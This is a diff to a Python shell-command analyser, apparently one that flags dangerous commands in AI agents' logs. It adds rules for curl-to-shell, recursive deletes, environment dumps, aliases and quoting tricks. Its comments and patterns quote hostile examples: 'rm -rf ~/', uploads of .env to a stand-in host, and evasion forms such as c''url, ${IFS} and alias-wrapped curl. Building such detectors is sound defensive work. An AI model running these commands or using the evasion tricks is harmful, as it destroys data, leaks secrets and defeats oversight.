@@ -30,7 +30,10 @@ _CODE_RUNNERS = {"python", "python3", "py", "node", "deno", "bun", "perl", "ruby
 _POWERSHELL_VALUES = ("-ex", "-ep", "-w", "-v", "-inp", "-o", "-config", "-wd", "-wo", "-settingsfile", "-custompipename")
 # Programs that run another program. The letters are the options of each that take a value, which is skipped.
 _WRAPPERS = {"sudo": "ughpCDRTU", "doas": "uC", "env": "uCS", "time": "", "nohup": "", "command": "", "exec": "a",
-             "xargs": "IEnPLsd", "nice": "n", "timeout": "sk", "stdbuf": "", "start": "", "call": "", "watch": "n"}
+             "xargs": "IEnPLsd", "nice": "n", "timeout": "sk", "stdbuf": "", "start": "", "call": "", "watch": "n",
+             "setsid": "", "busybox": "", "ionice": "cnp", "chronic": "", "unbuffer": ""}
+# Words of the shell's grammar that stand before a command: ( rm -rf ~/ ), { rm -rf ~/; }, if x; then rm -rf ~/; fi
+_GROUPING = {"(", "{", "!", "then", "do", "else", "elif", "if", "while", "until"}
 _CURL_UPLOAD = re.compile(r"^(-d|--data.*|-F|--form.*|-T|--upload-file|--json)$")
 _INLINE_NET = re.compile(
     r"requests\.(post|put|patch)|httpx\.(post|put|patch)|urllib\.request|urllib3|aiohttp|http\.client|"
@@ -84,7 +87,7 @@ class _Chain:
 
 _I = re.IGNORECASE
 _PIPE_TO_SHELL = [
-    _Chain(r"\b(curl|wget)\b", "|;&\n", r"\|\s*(sudo\s+)?(ba|z|da|k)?sh\b", at_stop=True),
+    _Chain(r"\b(curl|wget)\b", "|;&\n", r"\|&?\s*(sudo\s+(-\S+\s+)*)?([\w.~/-]*/)?(ba|z|da|k)?sh\b", at_stop=True),
     _Chain(r"\b(curl|wget)\b", "|;&\n", r"\|\s*(sudo\s+)?(python[0-9.]*|node|perl|ruby)\b", at_stop=True),
     _Chain(r"\bbase64\s+(-d|-D|--decode)\b", "|;&\n", r"\|\s*(sudo\s+)?((ba|z|da)?sh|python[0-9.]*)\b", at_stop=True),
     re.compile(r"\b(ba|z)?sh\s+<\(\s*(curl|wget)\b"),
@@ -104,6 +107,7 @@ _PIPE_TO_SHELL = [
     _Chain(r"\bregsvr32(\.exe)?\b", "|;&\n", r"/i:\s*[\"']?https?:", flags=_I),
     _Chain(r"\bmsiexec(\.exe)?\b", "|;&\n", r"/i\s+[\"']?https?://", flags=_I),
 ]
+_PIPE_TO_SHELL_POSIX = _PIPE_TO_SHELL[:6]       # the shapes of a POSIX shell, which a printed text also raised before
 
 _DESTRUCTIVE = [
     (_Chain(r"\bgit\s+push\b", "\n", r"\s--force(?!-with-lease)\b|\s-f\b|\s\+\S"), "force push"),
@@ -135,6 +139,11 @@ _RM_BROAD = re.compile(
     r"[A-Za-z]:[\\/]?\*?|[A-Za-z]:[\\/](Users|Windows|Program Files)[\\/]?\*?|"
     r"(\$env:USERPROFILE|\$env:HOMEPATH|%USERPROFILE%|%HOMEPATH%)[\\/]?\*?)$", re.IGNORECASE)
 _DELETERS = {"rm", "remove-item", "ri", "del", "erase", "rd", "rmdir"}
+# Folders of a project that a build or an install makes again. Under their own name, with no drive, no .. and no
+# variable before them: Remove-Item -Recurse -Force node_modules
+_REMADE = re.compile(r"(?:\.[\\/])?(?:[\w@+-][\w.@+-]*[\\/])*(?:node_modules|dist|build|out|target|bin|obj|coverage|htmlcov|"
+                     r"__pycache__|\.pytest_cache|\.mypy_cache|\.ruff_cache|\.tox|\.venv|venv|\.next|\.nuxt|\.cache|"
+                     r"\.gradle|\.turbo|\.parcel-cache|[\w.+-]+\.egg-info)[\\/]?", re.IGNORECASE)
 # Settings of git that name a program to run, or change where a remote points.
 _GIT_RUNS = re.compile(r"^(?:core\.(?:sshCommand|fsmonitor|hooksPath|gitProxy|askPass)|credential\.helper|"
                        r"credential\..+\.helper|url\..+\.(?:pushI|i)nsteadOf|include\.path|protocol\.ext\.allow|"
@@ -143,17 +152,31 @@ _WINDOWS_TEXT = re.compile(
     r"(?:^|[\s;|&(=\"'])(?:[A-Za-z]:\\|\.\.?\\|~\\|\\\\[\w.-]+\\|%\w+%|\$env:\w+)|"
     r"\b(?:Get|Set|New|Remove|Invoke|Add|Copy|Move|Out|Start|Stop|Test|Select|Where|ForEach|Write|Import|Export|"
     r"ConvertTo|ConvertFrom|Register|Clear|Format|Rename|Resolve|Join|Split|Measure|Expand|Compress|Send|Read)"
-    r"-[A-Z][A-Za-z]+\b")
-_SUBSTITUTION = re.compile(r"\$\(((?:[^()]|\([^()]{0,2000}\)){0,4000})\)|<\(((?:[^()]|\([^()]{0,2000}\)){0,4000})\)")
+    r"-[A-Z][A-Za-z]+\b|"
+    r"@['\"][ \t\r]*\n|\b(?:iex|irm|iwr)\b|\.exe\b|\b[Ee]nv:")
 _BACKTICKS = re.compile(r"`([^`]{1,4000})`")
-_BASE64_TO_SHELL = re.compile(r"\b(?:echo|printf)\s+(?:-\w+\s+)*[\"']?([A-Za-z0-9+/]{16,}={0,2})[\"']?\s*\|\s*base64\s+(?:-d|-D|--decode)\b")
+_BRACKET_ANYWHERE = re.compile(r"[$<]\(|[()]")
+_BRACKET = re.compile(r"'[^']*'|\"(?:[^\"\\$]|\\.|\$(?!\())*\"|" + _BRACKET_ANYWHERE.pattern)
+_BASE64_TO_SHELL = re.compile(r"\b(?:echo|printf)\s+(?:-\w+\s+)*[\"']?([A-Za-z0-9+/]{4,}={0,2})[\"']?\s*\|\s*base64\s+(?:-d|-D|--decode)\b")
 # Data put into the address: curl "https://collect.example/?d=$(base64 .env)"
 _FETCHER = re.compile(r"\b(?:curl|wget|iwr|irm|Invoke-WebRequest|Invoke-RestMethod)(?:\.exe)?\b", re.IGNORECASE)
 _URL_RUN = re.compile(r"https?://[^\s'\"`$]*", re.IGNORECASE)
 _STOPS = re.compile(r"[|;&\n]")
 _HELPERS = {"store", "cache", "osxkeychain", "manager", "manager-core", "wincred", "libsecret", "gnome-keyring"}
 _ENV_DUMP = re.compile(r"\[(?:System\.)?Environment\]::GetEnvironmentVariables\(", re.IGNORECASE)
-_MAX_NESTING = 3        # commands inside commands that are opened up
+_MAX_NESTING = 30       # commands inside commands that are opened up, while the room below lasts
+_ROOM = 50_000          # characters of wrapped commands that are opened up for any command, and
+_ROOM_TIMES = 2         # this many times its own length for a longer one. Past that, they are read flat
+# What stands before a command that another command wraps. Taken away, the innermost command is left to read.
+_WRAPS = re.compile(r"(?:^|(?<=[\s;&|(]))(?:sudo|doas|env|eval|exec|nohup|command|time|(?:ba|z|da|k|a)?sh|cmd|powershell|pwsh)"
+                    r"(?:\.exe)?(?:\s+[-/]\w+)*\s+", re.IGNORECASE)
+_IFS = re.compile(r"\$\{IFS\}|\$IFS\b")
+_JOINED_LINE = re.compile(r"(?<!\\)((?:\\\\)*)\\\n")     # a backslash that is not itself escaped, at the end of a line
+# A PowerShell command that only prints a quoted text. `Write-Output 'irm x | iex is dangerous'` runs nothing.
+_PRINTS = re.compile(r"[\s;]*(?:Write-(?:Output|Host|Verbose|Warning|Debug|Information)|echo)[ \t]+'[^'\n]*'[ \t\r]*(?:[;\n]|$)",
+                     re.IGNORECASE)
+_FETCHERS = {"curl", "wget", "iwr", "irm", "invoke-webrequest", "invoke-restmethod"}
+_RUNS_INPUT = _POSIX_SHELLS | _POWERSHELL | {"cmd", "iex", "invoke-expression"}
 
 
 @dataclass
@@ -208,14 +231,20 @@ def _windows_words(command: str) -> list[str]:
     words: list[str] = []
     word: list[str] = []
     quote, i, n = "", 0, len(command)
+    variable = False        # the word so far is $name: kept as it is read, since a join at every = takes minutes
 
     def end() -> None:
+        nonlocal variable
+        variable = False
         if word:
             words.append("".join(word))
             word.clear()
 
+    bound = -1              # the end of a line that holds a #: a comment in PowerShell, so no string runs past it
     while i < n:
         c = command[i]
+        if 0 <= bound <= i:
+            quote, bound = "", -1
         if quote:
             if c == quote and command.startswith(quote * 2, i):
                 word.append(c)                              # '' inside '...' is one quote
@@ -229,16 +258,20 @@ def _windows_words(command: str) -> list[str]:
             else:
                 word.append(c)
                 i += 1
-        elif c == "#" and not word:
-            j = command.find("\n", i)                       # a comment, to the end of the line
-            i = n if j < 0 else j
-        elif command.startswith("<#", i) and not word:
-            j = command.find("#>", i + 2)                   # a block comment
-            i = n if j < 0 else j + 2
+        elif c == "#" and not word and bound < 0 and not command.startswith("#>", i):
+            bound = command.find("\n", i)                   # in cmd # is a word like any other, and what follows an
+            bound = n if bound < 0 else bound               # & after it runs: the line is read on as commands
+            word.append(c)
+            i += 1
+        elif (command.startswith("<#", i) and not word) or command.startswith("#>", i):
+            end()                                           # a comment in PowerShell, and not one in cmd, where
+            words.append(";")                               # `ver <# & curl ...` runs curl: it is read as commands
+            i += 2
         elif c in "'\"":
-            quote = c
+            quote, variable = c, False
             i += 1
         elif c in "`^" and i + 1 < n:
+            variable = False
             if command[i + 1] not in "\r\n":                # at the end of a line it joins the next line on
                 word.append(command[i + 1])
             i += 2
@@ -256,12 +289,12 @@ def _windows_words(command: str) -> list[str]:
                 j += 1
             words.append(command[i:j])
             i = j
-        elif c == "=" and word[:1] == ["$"] and re.fullmatch(r"\$[\w:]+", "".join(word)):
+        elif c == "=" and variable and len(word) > 1:
             end()
             words.append("=")                               # $x=command reads like $x = command
             i += 1
         elif c in "<>":
-            if "".join(word) in ("1", "2", "3", "4", "5", "6", "*"):
+            if len(word) == 1 and word[0] in "123456*":
                 word.clear()                                # 2> is a redirect of stream 2, not a word "2"
             end()
             j = i
@@ -272,6 +305,7 @@ def _windows_words(command: str) -> list[str]:
             words.append(command[i:j])
             i = j
         else:
+            variable = c == "$" if not word else variable and (c.isalnum() or c in "_:")
             word.append(c)
             i += 1
     end()
@@ -306,7 +340,7 @@ def _program(words: list[str]) -> tuple[str, list[str]]:
     while i < n:
         word = words[i]
         name = _name(word)
-        if re.match(r"^[A-Za-z_]\w*=", word) or word in ("&", "."):
+        if re.match(r"^[A-Za-z_]\w*=", word) or word in ("&", ".") or word in _GROUPING:
             i += 1                                          # VAR=value before a command, PowerShell's call operator
         elif word.startswith("$") and i + 1 < n and words[i + 1] == "=":
             i += 2                                          # $x = command
@@ -579,18 +613,104 @@ def _lift_powershell(command: str) -> tuple[str, list[_Here]]:
     return "\n".join(out), heres
 
 
-def _target_is_text(target: str, later: list[str]) -> bool:
-    """A file written from a here-document that only holds text: a document that nothing later in the command uses."""
+# A here-document is left out only when it is certain that it only becomes text. These decide that.
+_TOKEN = re.compile(r"[^\s;&|<>()=`,]+")
+# What can stand for any text in a word: a variable, a glob, a brace list, and an escape or quote left inside it.
+_WILD = re.compile(r"\$\{[^}]*\}?|\$[\w:]*|%\w*%?|\[[^\]]*\]?|\{[^}]*\}?|[*?'\"^!]")
+_WILD_POSIX = re.compile(_WILD.pattern[:-1] + r"\\]")
+# A command that gives a name another meaning: cat() { sh; }, alias cat=sh, PATH=. cat, Set-Alias echo iex
+_REDEFINES = re.compile(r"\(\s*\)|\b(?:function|alias|[sn]al|Set-Alias|New-Alias|Set-Item|enable|hash)\b|PATH=|\$env:PATH\b",
+                        re.IGNORECASE)
+_PLAIN_CAT = re.compile("\\$\\(\\s*cat\\s*<<-?\\s*['\"]?[\\w.-]+['\"]?\\s*\x00here(\\d+)\x00[\\s;]*\\)")
+_SINKS = ("/dev/null", "/dev/stdout", "/dev/stderr", "$null", "nul")
+# The subcommands of git and its hosts' tools that take standard input as a message or a patch. None of them can
+# be given another meaning by an alias, which `git -c alias.x='!sh' x` does to any other name.
+_TAKES_MESSAGE = {"git": {"commit", "tag", "notes", "merge", "commit-tree", "hash-object", "apply", "am", "patch-id",
+                          "stripspace", "interpret-trailers"},
+                  "gh": {"pr", "issue", "release", "gist", "api", "repo", "label", "project"},
+                  "glab": {"mr", "issue", "release", "api", "snippet"},
+                  "hub": {"pull-request", "pr", "issue", "release", "api"}}
+_MAX_PATTERNS = 64
+
+
+def mentions(words: list[str], windows: bool) -> tuple[dict[str, int], set[tuple[str, str]]]:
+    """The file names that words could mean, in lower case: each plain name with how often it stands there, and
+    (start, end) for each name with a part that the shell fills in, as n.m* and $f.md have.
+
+    Words are split again at spaces and shell punctuation, so that a name inside a quoted command counts. A quote
+    or an escape left inside a name stands for any text, as a variable does: when in doubt a name matches.
+    """
+    names: dict[str, int] = {}
+    patterns: set[tuple[str, str]] = set()
+    wild, separators = (_WILD, r"[\\/]") if windows else (_WILD_POSIX, "/")
+    for word in words:
+        if windows and word[:1] == "-" and ":" in word:
+            word = word.split(":", 1)[1]                # -Path:notes.md
+        for token in _TOKEN.findall(word):
+            base = re.split(separators, token)[-1].lower()
+            found = list(wild.finditer(base))
+            if found:
+                patterns.add((base[:found[0].start()], base[found[-1].end():]))
+            elif base:
+                names[base] = names.get(base, 0) + 1
+    return names, patterns
+
+
+def named_by(name: str, patterns: set[tuple[str, str]]) -> bool:
+    """True when one of the patterns of mentions() could mean this file name. Many patterns: any of them could."""
+    name = name.lower()
+    return len(patterns) > _MAX_PATTERNS or any(
+        len(name) >= len(a) + len(b) and name.startswith(a) and name.endswith(b) for a, b in patterns)
+
+
+def _file_name(path: str) -> str:
+    return re.split(r"[\\/]", path.strip("'\""))[-1].lower()
+
+
+def _document(target: str) -> bool:
+    """A file that only holds text by its name: notes.md. Not a script, a startup file, or a name still to be filled in."""
     target = target.strip("'\"")
-    if target in ("/dev/null", "/dev/stdout", "/dev/stderr", "$null", "NUL"):
+    if target.lower() in _SINKS:
         return True
-    name = re.split(r"[\\/]", target)[-1]
-    if "." not in name or name.rsplit(".", 1)[-1].lower() not in _DOCUMENTS:
-        return False                                    # a script, a startup file, or a file without an ending
-    from .signs import persistence_path
-    if persistence_path(target):
+    name = _file_name(target)
+    if _WILD_POSIX.search(target.replace("\\", "/")) or "." not in name or name.rsplit(".", 1)[-1] not in _DOCUMENTS:
         return False
-    return not any(w == target or w == name or w.endswith(("/" + name, "\\" + name)) for w in later)
+    from .signs import persistence_path
+    return not persistence_path(target)
+
+
+def _takes_text(clean: list[str], windows: bool) -> bool:
+    """True when a simple command surely only keeps what it is given: cat, tee, echo and printf under their own
+    names, git and gh taking a message. Not behind `env -S 'bash -s'`, a path of its own, or an alias."""
+    words = clean[1:] if clean[:1] == ["sudo"] and not clean[1:2] == ["sudo"] else clean
+    if not words:
+        return False
+    first, args = words[0].lower(), words[1:]
+    if windows:
+        first = first.removesuffix(".exe")
+        if first in _PS_KEEPS_TEXT - _MESSAGES:
+            return True
+    elif first in _KEEPS_TEXT or first.startswith(("/bin/", "/usr/bin/")) and first.rsplit("/", 1)[-1] in _KEEPS_TEXT:
+        return True
+    return first in _TAKES_MESSAGE and args[:1] != [] and args[0].lower() in _TAKES_MESSAGE[first]
+
+
+def _targets(clean: list[str], windows: bool) -> tuple[list[str], bool]:
+    """The files a simple command writes what it is given to, and whether every redirect in it is a plain one."""
+    targets, plain = [], True
+    for i, w in enumerate(clean):
+        if w in (">", ">>", ">|", "1>", "1>>"):
+            targets.append(clean[i + 1] if i + 1 < len(clean) else "")
+        elif w[:1] in "<>" and set(w) <= set("<>&|") or w[:2] in (">(", "<("):
+            plain = False                               # <file, >&3, <<<, tee >(sh): not known to be text
+    prog, args = _program(clean)
+    if windows:
+        targets += [t for t in (_value(args, "path", "filepath", "literalpath"),) if t]
+        if prog in ("set-content", "add-content", "out-file", "sc", "ac") and not targets:
+            targets += _positional(args)[:1]
+    elif prog == "tee":
+        targets += [a for a in args if not a.startswith("-")]
+    return targets, plain
 
 
 def _documents(parts: list[tuple[list[str], bool]], heres: list[_Here], lifted: str,
@@ -600,75 +720,111 @@ def _documents(parts: list[tuple[list[str], bool]], heres: list[_Here], lifted: 
     Returns the ones to read as commands, as (script, shell); the ones that are also code for an interpreter; the
     text the rules read, which is the command with every here-document put back except the ones that are only text;
     and (file, text) for each text written to a file, so that a later command that runs the file can be read.
-    `cat > notes.md <<EOF` is text. `cat <<EOF | sh`, `cat > x.sh <<EOF`, `sudo -s <<EOF` and `psql <<EOF` are
-    read as commands. `python3 - <<EOF` is code, and is read as commands too.
+
+    A here-document is only text when that is certain: cat, tee, echo or printf, under its own name, writes it to
+    the screen or to a document that nothing else in the command could name, by its name, a glob or a variable;
+    or git or gh takes it as a message. Nothing may be piped on, redirected elsewhere or redefined. Anything else
+    is read as commands as well, so that a finding is reported for both readings rather than for neither:
+    `cat <<EOF | sh`, `cat > x.sh <<EOF`, `cat > n.md <<EOF` followed by `sh n.m*`, `sudo -s <<EOF`, `psql <<EOF`.
+    `python3 - <<EOF` is code, and is read as commands too.
     """
     scripts: list[tuple[str, str]] = []
     code: list[str] = []
     dropped: set[int] = set()
     written: list[tuple[str, str]] = []
-    words = [w for seg, _ in parts for w in seg]
+    if not heres:
+        return scripts, code, lifted, written
+    redefined = bool(_REDEFINES.search(lifted))
+    plans = []          # for each simple command that holds a here-document: what reads it and where it goes
     for n, (seg, _) in enumerate(parts):
         held = [int(m.group(1)) for w in seg for m in _MARK.finditer(w)]
         if not held:
             continue
-        clean = [w for w in (_MARK.sub("", w) for w in seg) if w]
-        for at in [i for i, w in enumerate(clean) if w in ("<<", "<<-")][::-1]:
-            del clean[at:at + 2]                        # the operator and its word are not arguments
-        prog, args = _program(clean)
-        readers = [prog]
-        for later, piped in parts[n + 1:]:              # and whatever it is piped into
+        chain = [seg]
+        for later, piped in parts[n + 1:n + 9]:         # and whatever it is piped into
             if not piped:
                 break
-            readers.append(_program(later)[0])
-        rest = [w for seg2, _ in parts[n + 1:] for w in seg2]
-        targets = [clean[i + 1] for i, w in enumerate(clean[:-1]) if w in (">", ">>", ">|", "1>", "1>>")]
-        if windows:
-            targets += [t for t in (_value(args, "path", "filepath", "literalpath"),) if t]
-            if prog in ("set-content", "add-content", "out-file", "sc", "ac") and not targets:
-                targets += _positional(args)[:1]
-        elif prog == "tee":
-            targets += [a for a in args if not a.startswith("-") and not a.startswith(">(")]
+            chain.append(later)
+        cleans = []
+        for link in chain:
+            clean = [w for w in (_MARK.sub("", w) for w in link) if w]
+            for at in [i for i, w in enumerate(clean) if w in ("<<", "<<-")][::-1]:
+                del clean[at:at + 2]                    # the operator and its word are not arguments
+            cleans.append(clean)
+        readers = [_program(clean)[0] for clean in cleans]
+        found = [_targets(clean, windows) for clean in cleans]
+        targets = [t for ts, _ in found for t in ts]
+        if windows:                                     # @'...'@ | Out-File notes.md: the text stands alone first
+            keeps = all(_takes_text(c, True) or (not c and i == 0) for i, c in enumerate(cleans)) and any(readers)
+        else:
+            keeps = len(chain) == 1 and _takes_text(cleans[0], False)
+        keeps = keeps and not redefined and len(chain) < 9 and all(plain for _, plain in found)
+        quoted = {int(m.group(1)) for w in seg for m in _PLAIN_CAT.finditer(w)}     # "$(cat <<'EOF' ... )", whole
+        plans.append((held, readers, targets, keeps, quoted))
+    names: dict[str, int] = {}
+    patterns: set[tuple[str, str]] = set()
+    if any(keeps for _, _, _, keeps, _ in plans):       # every other word of the command, to see what it could name
+        names, patterns = mentions([_MARK.sub("", w) for seg, _ in parts for w in seg], windows)
+        for own in mentions([t for _, _, targets, _, _ in plans for t in targets], windows)[0].items():
+            names[own[0]] = names.get(own[0], 0) - own[1]
+    for held, readers, targets, keeps, quoted in plans:
+        text_only = keeps and all(_document(t) and (t.strip("'\"").lower() in _SINKS or (
+            names.get(_file_name(t), 0) <= 0 and not named_by(_file_name(t), patterns))) for t in targets)
         for k in held:
             if k >= len(heres):
                 continue
             here = heres[k]
-            if here.in_substitution:
-                text_only = prog in _MESSAGES | {"echo", "printf"} and len(readers) == 1
-            elif windows:
-                text_only = all(r in _PS_KEEPS_TEXT or r == "" for r in readers) and any(readers) \
-                    and all(_target_is_text(t, rest) for t in targets)
-            else:
-                text_only = len(readers) == 1 and (prog in _MESSAGES or (
-                    prog in _KEEPS_TEXT and all(_target_is_text(t, rest) for t in targets)))
-            if any(w.startswith(">(") or w.startswith("<(") for w in clean):
-                text_only = False                       # tee >(sh): a process reads what is written
             if here.expands:                            # $(...) in an unquoted body runs, whatever reads the body
                 scripts.extend((inner, "powershell" if windows else "bash") for inner in _substitutions(here.text))
-            if text_only:
+            if text_only and (not here.in_substitution or k in quoted and readers[0] not in ("cat", "tee")):
                 dropped.add(k)
                 written.extend((t, here.text) for t in targets)
                 continue
             runner = next((r for r in readers if r in _POWERSHELL or r in ("iex", "invoke-expression", "cmd")), "")
             shell = "powershell" if runner in _POWERSHELL or runner.startswith("i") else "cmd" if runner == "cmd" else (
-                "powershell" if windows and runner else "bash")
+                "powershell" if windows else "bash")         # $s = @'...'@ and then iex $s: PowerShell all the same
             if any(r in _CODE_RUNNERS for r in readers):
                 code.append(here.text)
                 if windows:
                     continue                            # code in a here-string: read as code only
             scripts.append((here.text, shell))
-    del words
     return scripts, code, _MARK.sub(lambda m: "" if int(m.group(1)) in dropped else
                                     heres[int(m.group(1))].text if int(m.group(1)) < len(heres) else "", lifted), written
 
 
-def _substitutions(text: str) -> list[str]:
-    return [m.group(1) or m.group(2) or "" for m in _SUBSTITUTION.finditer(text)] + _BACKTICKS.findall(text)
+def _substitutions(text: str, backticks: bool = True) -> list[str]:
+    """The commands inside $(...), <(...) and backticks, outermost first; what is inside those is found when each
+    is read in turn. Brackets are matched in one pass however deep they go. One that is never closed runs to the
+    end, so that an unmatched bracket hides nothing. The text is gone through twice, once stepping over quoted
+    text, where a bracket is only a character, and once not, in case what looks quoted is not."""
+    out: list[str] = []
+    for brackets in (_BRACKET, _BRACKET_ANYWHERE):
+        stack: list[int] = []       # where each open bracket's text starts, or -1 for a bracket that is only a bracket
+        depth = 0                   # how many of them are substitutions
+        for m in brackets.finditer(text):
+            c = m.group(0)
+            if c == ")":
+                if stack:
+                    start = stack.pop()
+                    if start >= 0:
+                        depth -= 1
+                        if not depth:
+                            out.append(text[start:m.start()])
+            elif c == "(":
+                stack.append(-1)
+            elif c[0] in "$<":
+                stack.append(m.end())
+                depth += 1
+        first = next((start for start in stack if start >= 0), None)
+        if first is not None:
+            out.append(text[first:])
+    return list(dict.fromkeys(out)) + (_BACKTICKS.findall(text) if backticks else [])
 
 
 # The command
 
-def analyse(command: str, shell: str = "", remotes: dict[str, str] | None = None, _depth: int = 0) -> CommandFacts:
+def analyse(command: str, shell: str = "", remotes: dict[str, str] | None = None, _depth: int = 0,
+            _windows: bool | None = None, _room: list[int] | None = None) -> CommandFacts:
     """What one command does, as far as its text shows.
 
     `shell` is the shell the agent ran it in when the log says so ("bash", "powershell", "cmd"). Without it, a
@@ -678,32 +834,87 @@ def analyse(command: str, shell: str = "", remotes: dict[str, str] | None = None
     """
     facts = CommandFacts()
     shell = shell.lower().removesuffix(".exe")
+    room = _room if _room is not None else [max(_ROOM, _ROOM_TIMES * len(command))]
     if shell in _POWERSHELL or shell == "cmd":
-        _read(facts, command, shell, True, remotes, _depth)
-    elif shell in _POSIX_SHELLS or not _looks_windows(command):
-        _read(facts, command, shell, False, remotes, _depth)
+        _read(facts, command, shell, True, remotes, _depth, room)
+    elif shell in _POSIX_SHELLS:
+        _read(facts, command, shell, False, remotes, _depth, room)
+    elif _windows is not None:              # inside a command that is read both ways: each reading keeps to its own
+        _read(facts, command, shell, _windows, remotes, _depth, room, both=True)
+    elif not _looks_windows(command):
+        _read(facts, command, shell, False, remotes, _depth, room)
     else:
-        _read(facts, command, shell, False, remotes, _depth)
+        _read(facts, command, shell, False, remotes, _depth, room, both=True)
         other = CommandFacts()
-        _read(other, command, shell, True, remotes, _depth)
+        again = room if _room is not None else [max(_ROOM, _ROOM_TIMES * len(command))]
+        _read(other, command, shell, True, remotes, _depth, again, both=True)
         _merge(facts, other)
     return facts
 
 
+def _aliased(words: list[str]) -> list[str]:
+    """Words with each alias the command itself defines put in place: alias zz=curl; zz -d @.env https://..."""
+    if "alias" not in words:
+        return words
+    aliases: dict[str, list[str]] = {}
+    out: list[str] = []
+    first, defining = True, False
+    for word in words:
+        if word and set(word) <= set(";&|()") and set(word) & set(";&|"):
+            first, defining = True, False
+            out.append(word)
+            continue
+        if first:
+            defining = word == "alias"
+            out.extend(aliases.get(word, [word]))
+        else:
+            out.append(word)
+            name, eq, value = word.partition("=")
+            if defining and eq and name:
+                aliases[name] = [w for w in _posix_words(value) if w] or [word]
+        first = False
+    return out
+
+
+def _only_prints(command: str) -> bool:
+    at, n = 0, len(command)
+    while at < n:
+        m = _PRINTS.match(command, at)
+        if not m or m.end() == at:
+            return not command[at:].strip()
+        at = m.end()
+    return n > 0
+
+
+def _flat(text: str, windows: bool) -> str:
+    """A command that wraps commands deeper than is followed, with the wrapping taken away: every quote, and each
+    `sh -c`, `sudo` and `eval` that stood before the next command. What is left is read once, as plain commands."""
+    return _WRAPS.sub(" ; ", re.sub(r"['\"]" if windows else r"['\"\\]", "", text))
+
+
 def _read(facts: CommandFacts, command: str, shell: str, windows: bool, remotes: dict[str, str] | None,
-          _depth: int) -> None:
+          _depth: int, room: list[int], both: bool = False) -> None:
     known_remotes = dict(remotes or {})
     # A here-document is not more commands. It is taken out before the command is split into words, and what it
     # is given to decides how it is read: commands for a shell, code for an interpreter, or text.
     lifted, heres = (_lift_powershell if windows else _lift_posix)(command.replace("\x00", " "))
-    parts = _split(_windows_words(lifted) if windows else _posix_words(lifted.replace("\n", " ; ")))
+    if not windows and "\\\n" in lifted:
+        lifted = _JOINED_LINE.sub(r"\1", lifted)                # cu\<newline>rl is curl
+    if not windows and "IFS" in lifted:
+        lifted = _IFS.sub(" ", lifted)                          # curl${IFS}-d${IFS}@.env
+    words = _windows_words(lifted) if windows else _aliased(_posix_words(lifted.replace("\n", " ; ")))
+    parts = _split(words)
     nested, code, command, written = _documents(parts, heres, lifted, windows)  # `command`: the text the rules read
+    # The rules that go by the text read it twice: as it stands, and as the shell takes it once quotes and escapes
+    # are gone. c''url, g\it and ir`m are curl, git and irm.
+    texts = [command, _MARK.sub("", " ".join(words))]
     facts.texts.extend(written)
     for text in code:                                           # open('.env') in code names a file as cat .env does
         facts.tokens.extend(_QUOTED.findall(text))
-    facts.pipe_to_shell = any(rx.search(command) for rx in _PIPE_TO_SHELL)
+    prints = _only_prints(command)
+    facts.pipe_to_shell = any(rx.search(t) for rx in (_PIPE_TO_SHELL_POSIX if prints else _PIPE_TO_SHELL) for t in texts)
     for rx, label in _DESTRUCTIVE:
-        if rx.search(command) and label not in facts.destructive:
+        if label not in facts.destructive and any(rx.search(t) for t in texts):
             facts.destructive.append(label)
     seen_hosts = set(facts.hosts)
     for u in URL.findall(command):
@@ -714,18 +925,24 @@ def _read(facts: CommandFacts, command: str, shell: str, windows: bool, remotes:
     if _ENV_DUMP.search(command):
         facts.dumps_env = True
 
-    interpreter = False
+    interpreter = fetched = False
     for seg, piped in parts:
         seg = [w for w in (_MARK.sub("", w) for w in seg) if w]
+        while seg and seg[-1] in (")", "}"):
+            seg.pop()                                           # ( env ), { env; }
         if not seg:
             continue
         prog, args = _program(seg)
-        first = _name(seg[0])
-        if first in ("env", "printenv") and not [w for w in seg[1:] if not w.startswith("-")]:
+        first = _name(next((w for w in seg if w not in _GROUPING), ""))
+        if first in ("env", "printenv") and not [w for w in seg[1:] if not w.startswith("-") and w not in _GROUPING]:
             facts.dumps_env = True
             facts.programs.append(first)
+        fetched = fetched and piped                             # curl ... | tr -d '\r' | sudo -E /bin/bash
         if not prog:
             continue
+        if fetched and prog in _RUNS_INPUT:
+            facts.pipe_to_shell = True
+        fetched = fetched or prog in _FETCHERS
         facts.programs.append(prog)
         facts.tokens.extend(seg)
         low = [a.lower() for a in args]
@@ -762,7 +979,7 @@ def _read(facts: CommandFacts, command: str, shell: str, windows: bool, remotes:
         if (prog == "sc" and low[:1] == ["create"]) or prog == "new-service":
             facts.written.append("windows-service")
         if prog == "git" and "config" in low[:4]:
-            setting = [a for a in args[low.index("config") + 1:] if not a.startswith("-")]
+            setting = [a for a in args[low.index("config") + 1:] if not a.startswith("-")] or [""]     # git config --list
             builtin = setting[0].lower().endswith(".helper") and len(setting) >= 2 and setting[1].split()[0] in _HELPERS
             if len(setting) >= 2 and _GIT_RUNS.match(setting[0]) and not builtin:
                 facts.written.append(".git/config")
@@ -776,14 +993,16 @@ def _read(facts: CommandFacts, command: str, shell: str, windows: bool, remotes:
                 facts.remotes[plain[2]] = host
 
         # The whole environment
-        if prog == "printenv" and not args or prog == "export" and args == ["-p"] or prog == "set" and not args:
+        if prog in ("printenv", "env") and not args or prog == "export" and args == ["-p"] or prog == "set" and not args:
             facts.dumps_env = True
         if prog in ("get-childitem", "gci", "dir", "ls", "get-item", "gi") and any(
                 re.fullmatch(r"env:[\\/]?\*?", a, re.IGNORECASE) for a in args):
             facts.dumps_env = True
 
         # Deletes
-        if prog in _DELETERS:
+        # A Windows command in a line read both ways is left to the Windows reading: this one has taken the
+        # backslashes out of its paths.
+        if prog in _DELETERS and (windows or not both or prog == "rm"):
             recursive = (any(re.match(r"^-\w*[rR]", a) or a == "--recursive" for a in args) if prog == "rm" and not windows
                          else _flag(args, "recurse", 1) or "/s" in low
                          or any(re.fullmatch(r"-[rfv]+", a) and "r" in a for a in low) or "--recursive" in low)
@@ -791,24 +1010,39 @@ def _read(facts: CommandFacts, command: str, shell: str, windows: bool, remotes:
                 targets = [a for a in plain if not (re.fullmatch(r"/[a-zA-Z]", a) and prog != "rm")]    # not /s, /q
                 targets.append(_value(args, "path", "literalpath"))
                 broad = [t for t in targets if t and _RM_BROAD.match(t)]
-                facts.destructive.append("recursive delete of " + broad[0] if broad else "recursive delete")
+                # Remove-Item -Recurse -Force node_modules is not reported. main did not report the Windows commands
+                # at all, and rm -rf of any folder stays reported as it was.
+                remade = prog != "rm" and any(targets) and all(_REMADE.fullmatch(t) for t in targets if t)
+                if broad or not remade:
+                    facts.destructive.append("recursive delete of " + broad[0] if broad else "recursive delete")
 
         # Commands inside this command
